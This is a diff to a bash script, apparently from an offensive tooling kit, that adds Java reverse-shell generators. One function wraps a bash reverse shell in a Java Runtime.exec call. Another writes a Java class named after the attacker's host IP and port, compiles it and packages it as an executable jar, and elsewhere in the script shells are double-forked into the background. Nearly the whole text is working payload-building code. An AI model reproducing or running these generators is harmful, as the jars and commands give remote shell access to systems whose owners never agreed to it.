@@ -24,7 +24,7 @@ get_bash_reverse_shell() {
     elif [[ -z $use_double_fork ]] || [[ "$use_double_fork" == "true" ]]; then
         reverse_shell='( ('"$reverse_shell"') & ) &'        
     fi
-    if [[ ! -z "$reverse_type" ]] && [[ $reverse_type == "java_exec" ]]; then
+    if [[ ! -z "$reverse_type" ]] && ( [[ $reverse_type == "java_exec" ]] || [[ $reverse_type == "java.exec" ]] ); then
         reverse_shell=$(echo $reverse_shell | sed 's/"/\\"/g')
         reverse_shell="{\"bash\", \"-c\" , \"$reverse_shell\"}"
     elif [[ -z "$reverse_type" ]] || [[ "$reverse_type" != "minimal" ]]; then
@@ -245,4 +245,41 @@ get_nodejs_reverse_shell_2() {
     fi
     local reverse_shell="require(\"child_process\").exec(\"$cmd\")"
     echo "$reverse_shell"
+}
+
+get_java_reverse_shell() {
+
+    if [[ -z $cmd ]]; then
+        local reverse_type="java.exec"
+        cmd=$(get_bash_reverse_shell)
+    fi
+    local reverse_shell="Runtime.getRuntime().exec(new String[]$cmd)"
+    echo "$reverse_shell"
+    
+}
+
+get_java_reverse_shell_jar() {
+
+    if [[ -z $cmd ]]; then
+        local reverse_type="java.exec"
+        cmd=$(get_bash_reverse_shell)        
+    fi
+    target_classname="ReverseShell_${host_ip}_${host_port}"
+    target_classname=$(echo "$target_classname" | sed 's/[^a-zA-Z0-9_]/_/g')
+    local reverse_class="
+public class $target_classname {
+    public static void main(String[] args) throws Exception {
+        String [] command = $cmd;
+        Runtime.getRuntime().exec(command);
+    }
+}
+"
+    if [[ -z $java_version ]]; then
+        java_version=11
+    fi
+    jarfile_name="$target_classname.jar";
+    echo "$reverse_class" > $target_classname.java
+    javac --release $java_version $target_classname.java
+    jar cfe $target_classname.jar $target_classname $target_classname.class
+
 }
